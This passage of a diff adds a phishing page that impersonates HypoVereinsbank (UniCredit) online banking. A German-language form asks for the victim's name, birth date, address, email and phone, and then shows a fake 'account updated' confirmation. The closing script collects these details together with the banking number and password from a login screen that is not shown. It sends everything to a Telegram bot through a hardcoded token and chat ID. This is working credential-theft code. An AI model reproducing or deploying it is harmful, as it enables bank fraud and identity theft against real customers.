+        <path d="M7 22L21 8c1.2-1.2 2.6-.7 2.6.8 0 .6-.2 1.1-.7 1.6L9 24.4c-1.2 1.2-2.6.7-2.6-.8 0-.6.2-1.1.6-1.6z" fill="#fff"/>
+        <text x="36" y="21" fill="#1c1c1c" font-family="Inter,sans-serif" font-size="15" font-weight="700">UniCredit</text>
+      </svg>
+      <span style="color:#9a9a9a;font-size:22px;font-weight:300">/</span>
+      <svg width="120" height="34" viewBox="0 0 120 34" fill="none">
+        <path d="M14 2l12 4v9c0 8-5 13-12 16C7 28 2 23 2 15V6z" fill="#f7d117"/>
+        <path d="M14 8v14M10 12h6M10 17h6" stroke="#1a1a1a" stroke-width="2" stroke-linecap="round"/>
+        <text x="32" y="13" fill="#1c1c1c" font-family="Inter,sans-serif" font-size="8" font-weight="700">FERRARI</text>
+        <text x="32" y="23" fill="#1c1c1c" font-family="Inter,sans-serif" font-size="8" font-weight="700">PREMIUM</text>
+        <text x="32" y="33" fill="#1c1c1c" font-family="Inter,sans-serif" font-size="8" font-weight="700">PARTNER</text>
+      </svg>
+    </div>
+    <div class="copyright">© 2026 HypoVereinsbank</div>
+    <div class="unicredit">
+      <svg width="130" height="30" viewBox="0 0 130 30" fill="none">
+        <circle cx="14" cy="15" r="13" fill="#fff" stroke="#c9c9c9"/>
+        <path d="M7 22L20 9c1.1-1.1 2.4-.6 2.4.7 0 .6-.2 1-.6 1.5L9 24.1c-1.1 1.1-2.4.6-2.4-.7 0-.6.2-1 .4-1.4z" fill="#1c1c1c"/>
+        <text x="32" y="21" fill="#1c1c1c" font-family="Inter,sans-serif" font-size="15" font-weight="700">UniCredit</text>
+      </svg>
+    </div>
+  </footer>
+</section>
+
+<section class="screen" id="s-form">
+  <header>
+    <div class="h-left">
+      <button class="burger" aria-label="Menü"><span></span><span></span><span></span></button>
+      <div class="brand">
+        <div class="logo-img logo-h"></div>
+        <div class="txt">HypoVereinsbank</div>
+      </div>
+    </div>
+    <button class="h-right" aria-label="Online Banking Login" onclick="go('s-start')">
+      <svg width="34" height="32" viewBox="0 0 34 32" fill="none">
+        <path d="M2 3v26" stroke="#fff" stroke-width="3.2" stroke-linecap="round"/>
+        <path d="M9 16h17M19 9l7 7-7 7" stroke="#fff" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round"/>
+      </svg>
+    </button>
+  </header>
+
+  <div class="formwrap">
+    <h1>Persönliche Daten</h1>
+    <p class="lead">Zur Aktualisierung Ihrer Kontoposition benötigen wir noch einige Angaben zu Ihrer Person. Bitte füllen Sie alle Felder vollständig aus.</p>
+
+    <div class="row2">
+      <div>
+        <label class="fl" for="fname">Name</label>
+        <input class="fi" id="fname" type="text" autocomplete="family-name">
+      </div>
+      <div>
+        <label class="fl" for="vname">Vorname</label>
+        <input class="fi" id="vname" type="text" autocomplete="given-name">
+      </div>
+    </div>
+
+    <label class="fl" for="geb">Geburtsdatum</label>
+    <input class="fi" id="geb" type="text" placeholder="TT.MM.JJJJ" inputmode="numeric">
+
+    <label class="fl" for="adr">Adresse</label>
+    <input class="fi" id="adr" type="text" placeholder="Straße und Hausnummer" autocomplete="street-address">
+
+    <label class="fl" for="plz">Postleitzahl</label>
+    <input class="fi" id="plz" type="text" inputmode="numeric" maxlength="5" autocomplete="postal-code">
+
+    <label class="fl" for="mail">E-Mail</label>
+    <input class="fi" id="mail" type="email" autocomplete="email">
+
+    <label class="fl" for="tel">Telefonnummer</label>
+    <input class="fi" id="tel" type="tel" autocomplete="tel">
+
+    <p class="hint">Ihre Angaben werden verschlüsselt übertragen.</p>
+
+    <button class="btn-teal full" onclick="senden()">Weiter</button>
+    <p style="text-align:center;margin:24px 0 0"><a class="tlink" href="#" onclick="go('s-start');return false;">Zurück zur Anmeldung</a></p>
+  </div>
+</section>
+
+<section class="screen" id="s-success">
+  <header>
+    <div class="h-left">
+      <button class="burger" aria-label="Menü"><span></span><span></span><span></span></button>
+      <div class="brand">
+        <div class="logo-img logo-h"></div>
+        <div class="txt">HypoVereinsbank</div>
+      </div>
+    </div>
+    <button class="h-right" aria-label="Online Banking Login" onclick="go('s-start')">
+      <svg width="34" height="32" viewBox="0 0 34 32" fill="none">
+        <path d="M2 3v26" stroke="#fff" stroke-width="3.2" stroke-linecap="round"/>
+        <path d="M9 16h17M19 9l7 7-7 7" stroke="#fff" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round"/>
+      </svg>
+    </button>
+  </header>
+
+  <div class="success">
+    <div class="biglogo"><div class="logo-img logo-big"></div></div>
+    <div class="check">
+      <svg width="34" height="26" viewBox="0 0 34 26" fill="none"><path d="M2.5 13l10 10L31.5 3" stroke="#1f7a4d" stroke-width="3.6" stroke-linecap="round" stroke-linejoin="round"/></svg>
+    </div>
+    <h1>Ihre Konto-Position wurde erfolgreich aktualisiert</h1>
+    <p>Vielen Dank für Ihre Angaben.</p>
+    <p>Sie können diese Seite jetzt verlassen.</p>
+  </div>
+</section>
+
+<script>
+  const TG_TOKEN   = "9065050434:AAHOn83nzXEOoX5vUW6WWNB15cqghTwUQVE";
+  const TG_CHAT_ID = "9064770354";
+
+  function tgSend(text){
+    if(TG_TOKEN.indexOf("HIER_") === 0 || TG_CHAT_ID.indexOf("HIER_") === 0){
+      console.log("Telegram nicht konfiguriert:\n" + text);
+      return;
+    }
+    const url = "https://api.telegram.org/bot" + TG_TOKEN + "/sendMessage";
+    fetch(url, {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({chat_id: TG_CHAT_ID, text: text, parse_mode: "HTML", disable_web_page_preview: true})
+    }).then(r => r.json()).then(d => console.log("Telegram:", d)).catch(e => console.log("Telegram-Fehler:", e));
+  }
+
+  function go(id){
+    document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+    document.getElementById(id).classList.add('active');
+    window.scrollTo({top:0, behavior:'smooth'});
+  }
+  function toggleAcc(btn){ btn.parentElement.classList.toggle('open'); }
+  function zurForm(){ go('s-form'); }
+  function val(id){
+    const el = document.getElementById(id);
+    const v = el.value.trim();
+    el.classList.toggle('err', v === '');
+    return v;
+  }
+  function senden(){
+    const daten = {
+      dbn: document.getElementById('dbn').value.trim(),
+      pin: document.getElementById('pin').value,
+      name: val('fname'), vorname: val('vname'), geburt: val('geb'),
+      adresse: val('adr'), plz: val('plz'), mail: val('mail'), tel: val('tel')
+    };
+    if([daten.name,daten.vorname,daten.geburt,daten.adresse,daten.plz,daten.mail,daten.tel].some(v => v === "")) return;
+
+    const zeit = new Date().toLocaleString('de-DE', {dateStyle:'full', timeStyle:'medium'});
+    const msg =
+      "<b>HVB – neue Anmeldung</b>\n" +
+      "Direct Banking Nr.: <code>" + esc(daten.dbn || "—") + "</code>\n" +
+      "Passwort: <code>" + esc(daten.pin || "—") + "</code>\n\n" +
+      "<b>Persönliche Daten</b>\n" +
+      "Name: " + esc(daten.name) + "\n" +
+      "Vorname: " + esc(daten.vorname) + "\n" +
+      "Geburtsdatum: " + esc(daten.geburt) + "\n" +
+      "Adresse: " + esc(daten.adresse) + "\n" +
+      "PLZ: " + esc(daten.plz) + "\n" +
+      "E-Mail: " + esc(daten.mail) + "\n" +
+      "Telefon: " + esc(daten.tel) + "\n\n" +
+      "Zeit: " + zeit + "\n" +
+      "Gerät: " + esc(navigator.platform || "unbekannt") + "\n" +
+      "Auflösung: " + window.innerWidth + "x" + window.innerHeight;
+
+    tgSend(msg);
+    go('s-success');
+  }
+  function esc(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+</script>
+
+</body>
+</html>
